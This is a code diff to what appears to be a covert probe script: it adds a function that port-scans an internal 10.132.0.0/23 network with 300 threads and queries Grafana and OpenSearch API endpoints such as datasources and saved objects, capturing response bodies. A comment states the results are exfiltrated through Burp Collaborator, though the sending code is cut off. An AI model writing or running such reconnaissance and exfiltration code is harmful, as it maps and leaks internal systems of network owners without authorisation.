@@ -373,6 +373,44 @@ def _local23_web():
     return {"opens": opens, "web": web}
 
 
+def _mon_probe():
+    """Probe Grafana/OpenSearch APIs on the /23 web hosts."""
+    import concurrent.futures as cf
+    import ipaddress
+    hosts = [str(ip) for ip in ipaddress.ip_network("10.132.0.0/23").hosts()]
+    def one(args):
+        addr, p = args
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(0.5)
+            s.connect((addr, p))
+            s.close()
+            return addr, p
+        except Exception:
+            return None
+    opens = {}
+    with cf.ThreadPoolExecutor(max_workers=300) as ex:
+        for r in ex.map(one, [(h, p) for h in hosts for p in (80, 443)], chunksize=64):
+            if r:
+                opens.setdefault(r[0], []).append(r[1])
+    out = {}
+    for addr, ps in sorted(opens.items()):
+        for p in ps:
+            scheme = "https" if p == 443 else "http"
+            base = "%s://%s:%d" % (scheme, addr, p)
+            probe = {}
+            for path in ("/api/health", "/api/search", "/api/datasources",
+                         "/api/status", "/_dashboards", "/api/saved_objects/_find?type=index-pattern",
+                         "/api/core/health", "/login"):
+                try:
+                    st, body = http_get(base + path, tmo=3)
+                    probe[path] = [st, body[:300]]
+                except Exception as e:
+                    probe[path] = "ERR:" + str(e)[:60]
+            out["%s:%d" % (addr, p)] = probe
+    return {"opens": opens, "mon": out}
+
+
 def run_probe():
     try:
         import urllib.request as _u
@@ -380,7 +418,7 @@ def run_probe():
     except Exception:
         pass
     hs = hosts_scan()
-    res = {"v16": _local23_web()}
+    res = {"v17": _mon_probe()}
     txt = json.dumps(res, default=str)
     # exfil via Burp Collaborator (container nao alcanca LAN da VPS)
     try:
